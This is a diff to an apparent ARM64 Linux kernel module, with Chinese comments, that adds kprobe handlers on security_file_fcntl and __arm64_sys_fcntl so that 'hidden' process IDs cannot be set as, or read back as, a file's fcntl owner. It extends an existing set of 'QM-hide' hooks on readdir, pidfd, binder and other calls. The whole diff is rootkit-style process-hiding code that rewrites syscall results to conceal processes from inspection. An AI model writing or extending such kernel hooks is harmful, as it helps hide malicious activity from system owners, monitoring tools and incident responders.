@@ -653,6 +653,155 @@ static int qm_binder_ioctl_pre(struct kprobe *p, struct pt_regs *regs)
 	regs->pc = regs->regs[30];
 	return 1;
 }
+
+static bool qm_f_owner_hidden(struct file *file, enum pid_type *pid_type)
+{
+	struct fown_struct *f_owner;
+	bool hidden = false;
+
+	if (!file)
+		return false;
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(6, 12, 0)
+	f_owner = file_f_owner(file);
+#else
+	f_owner = &file->f_owner;
+#endif
+	if (!f_owner)
+		return false;
+	{
+		unsigned long flags;
+
+		read_lock_irqsave(&f_owner->lock, flags);
+		*pid_type = f_owner->pid_type;
+		if (*pid_type == PIDTYPE_TGID || *pid_type == PIDTYPE_PID) {
+			struct task_struct *task;
+
+			rcu_read_lock();
+			task = pid_task(f_owner->pid, *pid_type);
+			if (task)
+				hidden = pid_is_hidden(
+					READ_ONCE(task->tgid));
+			rcu_read_unlock();
+		}
+		read_unlock_irqrestore(&f_owner->lock, flags);
+	}
+	return hidden;
+}
+
+/*
+ * fcntl(F_SETOWN/F_SETOWN_EX) 可把隐藏 PID 写进文件 owner；
+ * F_GETOWN/F_GETOWN_EX 则可能读回。这里在 LSM hook 入口拦截：
+ * 写入命中返回 -ESRCH 阻止 do_fcntl。LSM hook 里的读取处理只是兜底，
+ * 真正的读回过滤由 __arm64_sys_fcntl 入口提前返回空 owner 完成。
+ */
+static int qm_file_fcntl_pre(struct kprobe *p, struct pt_regs *regs)
+{
+	struct file *file = (struct file *)regs->regs[0];
+	unsigned int cmd = (unsigned int)regs->regs[1];
+	unsigned long arg = regs->regs[2];
+	bool set_owner = cmd == F_SETOWN || cmd == F_SETOWN_EX;
+	bool get_owner = cmd == F_GETOWN || cmd == F_GETOWN_EX;
+	struct f_owner_ex owner = {};
+	enum pid_type pid_type = PIDTYPE_TGID;
+	bool hidden = false;
+
+	(void)p;
+	if (!file || (!set_owner && !get_owner))
+		return 0;
+	if (set_owner) {
+		if (cmd == F_SETOWN_EX) {
+			if (QM_copy_from_user_nofault(&owner,
+					(const void __user *)arg,
+					sizeof(owner))) {
+				regs->regs[0] = (unsigned long)-EFAULT;
+				regs->pc = regs->regs[30];
+				return 1;
+			}
+			if (owner.type == F_OWNER_PID)
+				pid_type = PIDTYPE_TGID;
+			else if (owner.type == F_OWNER_TID)
+				pid_type = PIDTYPE_PID;
+			else
+				return 0;
+		}
+		{
+			pid_t pid = cmd == F_SETOWN ? (pid_t)arg : owner.pid;
+
+			if (pid > 0) {
+				struct task_struct *task;
+
+				rcu_read_lock();
+				task = pid_task(find_vpid(pid), pid_type);
+				if (task)
+					hidden = pid_is_hidden(
+						READ_ONCE(task->tgid));
+				rcu_read_unlock();
+			}
+		}
+		if (!hidden)
+			return 0;
+		g_QM_hide_hits++;
+		regs->regs[0] = (unsigned long)-ESRCH;
+		regs->pc = regs->regs[30];
+		return 1;
+	}
+	if (!qm_f_owner_hidden(file, &pid_type))
+		return 0;
+	g_QM_hide_hits++;
+	if (cmd == F_GETOWN)
+		regs->regs[0] = 0;
+	else {
+		owner.type = pid_type == PIDTYPE_TGID ?
+			F_OWNER_PID : F_OWNER_TID;
+		if (QM_copy_to_user_nofault((void __user *)arg,
+				&owner, sizeof(owner)))
+			regs->regs[0] = (unsigned long)-EFAULT;
+		else
+			regs->regs[0] = 0;
+	}
+	regs->pc = regs->regs[30];
+	return 1;
+}
+
+/*
+ * security_file_fcntl 只能预置 F_GETOWN/F_GETOWN_EX 的结果，原生 do_fcntl
+ * 随后仍会覆盖。syscall 入口再拦一次，命中时直接返回空 owner。
+ */
+static int qm_fcntl_sys_pre(struct kprobe *p, struct pt_regs *regs)
+{
+	struct pt_regs *sys = qm_wrap_regs(regs);
+	unsigned int cmd;
+	struct file *file;
+	enum pid_type pid_type;
+
+	(void)p;
+	if (!sys)
+		return 0;
+	cmd = (unsigned int)sys->regs[1];
+	if (cmd != F_GETOWN && cmd != F_GETOWN_EX)
+		return 0;
+	file = fget((int)sys->regs[0]);
+	if (!file)
+		return 0;
+	if (!qm_f_owner_hidden(file, &pid_type)) {
+		fput(file);
+		return 0;
+	}
+	fput(file);
+	g_QM_hide_hits++;
+	if (cmd == F_GETOWN)
+		return qm_skip_syscall(regs, 0);
+	{
+		struct f_owner_ex owner = {};
+
+		owner.type = pid_type == PIDTYPE_TGID ?
+			F_OWNER_PID : F_OWNER_TID;
+		if (QM_copy_to_user_nofault((void __user *)sys->regs[2],
+				&owner, sizeof(owner)))
+			return qm_skip_syscall(regs, -EFAULT);
+	}
+	return qm_skip_syscall(regs, 0);
+}
 #endif
 
 static struct kretprobe g_pid_readdir_krp;
@@ -668,12 +817,16 @@ static struct kprobe g_pid_clock_gettime_kp;
 static struct kprobe g_pid_clock_getres_kp;
 static struct kprobe g_pid_cgroup_kp;
 static struct kprobe g_pid_binder_kp;
+static struct kprobe g_pid_fcntl_kp;
+static struct kprobe g_pid_fcntl_sys_kp;
 static int g_pid_pidfd_reg;
 static int g_pid_getpriority_reg;
 static int g_pid_clock_gettime_reg;
 static int g_pid_clock_getres_reg;
 static int g_pid_cgroup_reg;
 static int g_pid_binder_reg;
+static int g_pid_fcntl_reg;
+static int g_pid_fcntl_sys_reg;
 #endif
 
 static int ensure_pid_registered(void)
@@ -790,13 +943,37 @@ static int ensure_pid_registered(void)
 			g_pid_binder_kp.addr = NULL;
 		}
 	}
+	if (!g_pid_fcntl_reg) {
+		memset(&g_pid_fcntl_kp, 0, sizeof(g_pid_fcntl_kp));
+		g_pid_fcntl_kp.symbol_name = "security_file_fcntl";
+		g_pid_fcntl_kp.pre_handler = qm_file_fcntl_pre;
+		if (register_kprobe(&g_pid_fcntl_kp) == 0)
+			g_pid_fcntl_reg = 1;
+		else {
+			pr_info("[QM-hide] security_file_fcntl 挂不上\n");
+			g_pid_fcntl_kp.addr = NULL;
+		}
+	}
+	if (!g_pid_fcntl_sys_reg) {
+		memset(&g_pid_fcntl_sys_kp, 0,
+		       sizeof(g_pid_fcntl_sys_kp));
+		g_pid_fcntl_sys_kp.symbol_name = "__arm64_sys_fcntl";
+		g_pid_fcntl_sys_kp.pre_handler = qm_fcntl_sys_pre;
+		if (register_kprobe(&g_pid_fcntl_sys_kp) == 0)
+			g_pid_fcntl_sys_reg = 1;
+		else {
+			pr_info("[QM-hide] __arm64_sys_fcntl 挂不上\n");
+			g_pid_fcntl_sys_kp.addr = NULL;
+		}
+	}
 #endif
 	g_pid_probe_count = g_pid_readdir_reg + g_pid_lookup_reg +
 			    g_pid_revalidate_reg;
 #if defined(CONFIG_ARM64)
 	g_pid_probe_count += g_pid_pidfd_reg + g_pid_getpriority_reg +
 			     g_pid_clock_gettime_reg + g_pid_clock_getres_reg +
-			     g_pid_cgroup_reg + g_pid_binder_reg;
+			     g_pid_cgroup_reg + g_pid_binder_reg +
+			     g_pid_fcntl_reg + g_pid_fcntl_sys_reg;
 #endif
 	g_QM_hide_probes = hide_gd_n + kp_filldir_n + g_pid_probe_count;
 	return g_pid_probe_count ? 0 : -ENOENT;
@@ -938,6 +1115,14 @@ int unhide_all(void)
 	if (g_pid_binder_reg) {
 		unregister_kprobe(&g_pid_binder_kp);
 		g_pid_binder_reg = 0;
+	}
+	if (g_pid_fcntl_reg) {
+		unregister_kprobe(&g_pid_fcntl_kp);
+		g_pid_fcntl_reg = 0;
+	}
+	if (g_pid_fcntl_sys_reg) {
+		unregister_kprobe(&g_pid_fcntl_sys_kp);
+		g_pid_fcntl_sys_reg = 0;
 	}
 #endif
 	g_pid_probe_count = 0;
